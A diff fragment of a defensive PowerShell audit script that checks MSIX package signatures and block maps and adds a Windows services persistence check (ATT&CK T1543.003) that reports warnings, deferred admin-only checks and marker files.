+                $bf = Get-FileFacts $bmPath $probeLive $driveKindLive; $sf = Get-FileFacts $sgPath $probeLive $driveKindLive
+                if ((Test-InList ([string]$bf.State) @('signed', 'unsigned', 'unverified')) -and (Test-InList ([string]$sf.State) @('signed', 'unsigned', 'unverified'))) {
+                    $bmv = Test-BlockMapFile (Get-OpenPath $bmPath) $after.Substring($cut + 1) (Get-OpenPath $real) (Get-OpenPath $sgPath) ([string]$mk.Publisher)
+                } elseif ((Test-Same ([string]$sf.State) 'absent')) { $bmv = 'nosig' }
+                if ($bmv -ceq 'match') {
+                    $f = @{ State = 'signed'; CN = "MSIX package $full, signed ($($mk.Kind))"; RealPath = $real; OriginalName = ''; ProductName = ''; OsBinary = $false }
+                } elseif ($bmv -ceq 'unread' -and -not $script:tokenElevated) {
+                    $f = @{ State = 'unverified'; Why = "its MSIX package's block map ($full) is not one this standard-user token can read"; Defer = $true; RealPath = $real }
+                } else {
+                    $why = 'whose block map does not list this file'
+                    if ($bmv -ceq 'nomatch') { $why = 'whose block map lists this file with other contents' }
+                    if ($bmv -ceq 'unread') { $why = 'whose block map could not be read (or is larger than this check reads)' }
+                    if ($bmv -ceq 'nosig') { $why = 'whose block map is not the one the package''s own signature file vouches for' }
+                    $f.Status = "it is in MSIX package $full ($($mk.Kind)-signed), $why -- the package's signature does not cover it"
+                }
+            } elseif ($mk.Resolved -and $mk.Kind -ceq 'None') {
+                $f.Status = "it is in MSIX package $full, which is not signed"
+            } elseif ($mk.Resolved) {
+                $f.Status = "it is in MSIX package $full, signed $($mk.Kind) -- not vetted by the Store"
+            } elseif (-not $script:tokenElevated) {
+                $f = @{ State = 'unverified'; Why = "its MSIX package ($full) is not one this standard-user token can look up"; Defer = $true; RealPath = $real }
+            } else {
+                $f.Status = "it is in MSIX package $full, which Windows did not list"
+            }
+        }
+    }
+    $script:svcFacts[$Path] = $f
+    return $f
+}
+
 # ---- Run and RunOnce (-Part Run) (T1547.001) -----------------------------
 if ($Part -eq 'Run') {
     '--- [T1547.001] Run and RunOnce: commands Windows starts at sign-in ---'
@@ -4847,6 +6332,76 @@ if ($Part -eq 'Startup') {
     if ($suDeferred -gt 0) { if (-not (Write-Marker -Name 'cmdline_startup_deferred' -Sev ([string]$suDeferred))) { $wrote = $false } }
     if ($wrote) { [void](Write-Marker -Name 'cmdline_startup_done' -Sev 'done') }
     else { "[INFO] A marker file could not be written to $(Get-CleanText $MarkerDir): the audit records the Startup folder check as having produced no verdict." }
+    exit 0
+}
+
+# ---- Services (-Part Service) (T1543.003) ---------------------------------
+if ($Part -eq 'Service') {
+    '--- [T1543.003] Services: what Windows starts as a service, and the DLL its service hosts load ---'
+    $probeSvc = { param([string]$p) Get-ServiceImageFacts $p }
+    $svSpec = 'HKLM:\SYSTEM\CurrentControlSet\Services'
+    if ($CiServicesKey.Length -gt 0) { $svSpec = $CiServicesKey }
+    $rd = Read-ServiceEntries -Spec $svSpec
+    $grp = $null
+    if ($CiSvchostKey.Length -gt 0) { $grp = Read-SvchostGroups -Spec $CiSvchostKey } else { $grp = Read-SvchostGroups }
+    $me = Read-MachineEnvironment
+    $script:machineEnv = $me.Vars
+    if ($CiMachinePath.Length -gt 0) { $script:machineEnv['path'] = $CiMachinePath }
+    $svRoot = [string]$script:machineEnv['systemroot']
+    if ($svRoot.Length -lt 3) { $svRoot = $sysRoot }
+    $svDrive = $svRoot.Substring(0, 2)
+    $script:searchDirs = @(Get-SearchDirs -PathText ([string](Expand-WithTable ([string]$script:machineEnv['path']) $script:machineEnv).Text) -Root $svRoot)
+    $svc = $null; $fault = ''
+    if ($rd.State -ceq 'ok') {
+        $gRead = $null -ne $grp
+        if (-not $gRead) { $grp = @{} }
+        try { $svc = Get-ServiceReport -Services @($rd.Entries) -Groups $grp -GroupsRead $gRead -Probe $probeSvc -DriveKind $driveKindLive -Which $whichLive -SystemRoot $svRoot -SystemDrive $svDrive -Elevated $script:tokenElevated -MachineEnv $script:machineEnv }
+        catch { $svc = $null; $fault = Get-OneLine ([string]$_.Exception.Message) }
+    } else { $fault = "the Services key could not be read: $([string]$rd.Error)" }
+    if (-not ($svc -is [hashtable])) {
+        $svc = @{ Lines = @("[WARNING] Service check NOT performed -- this check failed before it could grade the services ($(Get-CleanText $fault)) (T1543.003)."); Sev = 'OK'; Gap = 'WARNING'; Deferred = 0; Hits = @() }
+    }
+    $svGap = [string]$svc.Gap
+    $svDeferred = [int]$svc.Deferred
+    $svLines = @($svc.Lines)
+    $svExtra = New-Object System.Collections.Generic.List[string]
+    if ([int]$rd.More -gt 0) {
+        $svExtra.Add("[WARNING] Service check NOT performed for $([int]$rd.More) service key(s) -- the Services key holds more than any Windows ($($script:MaxServiceKeys)), and this check stopped there (T1543.003).")
+        $svGap = 'WARNING'
+    }
+    if ($script:pathSkipped.Count) {
+        $svExtra.Add("[WARNING] Service check NOT performed for $($script:pathSkipped.Count) folder(s) on this account's search path: $(Get-CleanText ((@($script:pathSkipped.ToArray()) | Select-Object -First 8) -join '; ')) -- a service that names its program without a folder ($(Get-CleanText ((@($script:namesAsked.ToArray()) | Select-Object -First 8) -join ', '))) would be looked for there (T1543.003).")
+        $svGap = 'WARNING'
+    }
+    if ($script:budgetHit) {
+        $svExtra.Add("[WARNING] Service check NOT performed in full -- this check had looked at $($script:MaxLooks) files and stopped; the services it could not finish are named above as not read (T1543.003).")
+        $svGap = 'WARNING'
+    }
+    if ($script:pathDeferred.Count) {
+        $svExtra.Add("[DEFERRED - ADMIN REQUIRED] Services: $($script:pathDeferred.Count) folder(s) on this account's search path could not be read from this standard-user token: $(Get-CleanText ((@($script:pathDeferred.ToArray()) | Select-Object -First 8) -join '; ')). An audit run as administrator reads them.")
+        $svDeferred++
+    }
+    if (@($me.Conflicts).Count) {
+        $svExtra.Add("[WARNING] Service check NOT performed in full -- the machine's environment gives two values for $(Get-CleanText ((@($me.Conflicts) | Select-Object -First 6) -join '; ')): which one Windows fills in for a service is not something this check can tell. The Windows folder is taken from the folder Windows booted from; a service that uses any other of these is named as using a variable the machine does not define unambiguously (T1543.003).")
+        $svGap = 'WARNING'
+    }
+    if ($svExtra.Count) { $svLines = @($svLines | Where-Object { $_ -cnotmatch '^\[OK\] Services: \d+ service\(s\) graded, none raised' -and $_ -cnotmatch '^\[INFO\] Services: no service was found to grade' }) }
+    $svLines
+    $svExtra.ToArray()
+    if ($svc.Sev -ne 'OK') {
+        Write-WhenCaveat
+        foreach ($h in @($svc.Hits)) {
+            $fp = ''
+            if ($h.File) { $fp = Get-OpenPath ([string]$h.File) }
+            $w = Get-KeyWhen -Root $svSpec -KeyName ([string]$h.Name) -FilePath $fp
+            if ($w) { "  $(Get-CleanText (($svSpec -creplace ':', '') + '\' + [string]$h.Name))" + $w.Substring(1) }
+        }
+    }
+    if (-not (Write-Marker -Name 'cmdline_svc' -Sev $svc.Sev)) { $wrote = $false }
+    if (-not (Write-Marker -Name 'cmdline_svc_gap' -Sev $svGap)) { $wrote = $false }
+    if ($svDeferred -gt 0) { if (-not (Write-Marker -Name 'cmdline_svc_deferred' -Sev ([string]$svDeferred))) { $wrote = $false } }
+    if ($wrote) { [void](Write-Marker -Name 'cmdline_svc_done' -Sev 'done') }
+    else { "[INFO] A marker file could not be written to $(Get-CleanText $MarkerDir): the audit records the service check as having produced no verdict." }
     exit 0
 }
 
